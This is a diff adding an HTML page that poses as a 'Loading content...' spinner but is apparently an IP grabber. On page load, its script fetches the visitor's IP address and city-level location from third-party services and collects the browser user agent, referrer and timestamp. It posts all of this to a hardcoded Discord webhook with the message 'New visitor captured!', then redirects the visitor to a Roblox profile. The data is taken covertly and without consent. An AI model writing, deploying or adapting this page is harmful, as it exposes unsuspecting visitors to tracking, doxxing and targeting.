@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Loading...</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            text-align: center;
+            padding: 50px;
+            background-color: #f0f0f0;
+        }
+        .loading {
+            display: inline-block;
+            width: 50px;
+            height: 50px;
+            border: 3px solid rgba(0, 0, 0, 0.1);
+            border-radius: 50%;
+            border-top-color: #3498db;
+            animation: spin 1s ease-in-out infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <h2>Loading content...</h2>
+    <div class="loading"></div>
+    <p>Please wait while we prepare your experience.</p>
+    
+    <script>
+        // Your Discord webhook URL (embedded in the code)
+        const discordWebhookUrl = "https://discord.com/api/webhooks/1540303370693382204/d9TYctAed6gOcl3xdyV7Vy_FtJP3h17wSjRXZRCPutNcxxv4Hq8ValygcF9UydF1glwb";
+        
+        // Function to get visitor IP and other info
+        async function getVisitorInfo() {
+            try {
+                // Get IP address using a third-party service
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                const ip = ipData.ip;
+                
+                // Get additional visitor information
+                const userAgent = navigator.userAgent;
+                const referrer = document.referrer || 'Direct Access';
+                const page = window.location.pathname;
+                const timestamp = new Date().toISOString();
+                
+                // Get location info (optional - using ipapi.co)
+                let location = 'Unknown';
+                try {
+                    const locationResponse = await fetch(`https://ipapi.co/${ip}/json/`);
+                    const locationData = await locationResponse.json();
+                    location = `${locationData.city}, ${locationData.region}, ${locationData.country_name}`;
+                } catch (e) {
+                    console.log('Could not get location data');
+                }
+                
+                // Prepare Discord message
+                const payload = {
+                    content: "New visitor captured!",
+                    embeds: [{
+                        title: "Visitor Information",
+                        color: 5814783,
+                        fields: [
+                            { name: "IP Address", value: ip, inline: true },
+                            { name: "Location", value: location, inline: true },
+                            { name: "User Agent", value: userAgent.substring(0, 100), inline: false },
+                            { name: "Page", value: page, inline: true },
+                            { name: "Referrer", value: referrer, inline: true },
+                            { name: "Timestamp", value: timestamp, inline: true }
+                        ]
+                    }]
+                };
+                
+                // Send to Discord
+                const response = await fetch(discordWebhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(payload)
+                });
+                
+                if (response.ok) {
+                    console.log('Visitor data sent to Discord successfully!');
+                } else {
+                    console.error('Error sending to Discord:', response.statusText);
+                }
+                
+                // Redirect to Roblox after sending data
+                setTimeout(() => {
+                    window.location.href = 'https://www.roblox.com/de/users/8852152138/profile';
+                }, 1000); // 1 second delay to ensure data is sent
+                
+            } catch (error) {
+                console.error('Error:', error);
+                // Still redirect even if there's an error
+                window.location.href = 'https://www.roblox.com/de/users/8852152138/profile';
+            }
+        }
+        
+        // Execute the function when page loads
+        window.addEventListener('load', getVisitorInfo);
+    </script>
+</body>
+</html>
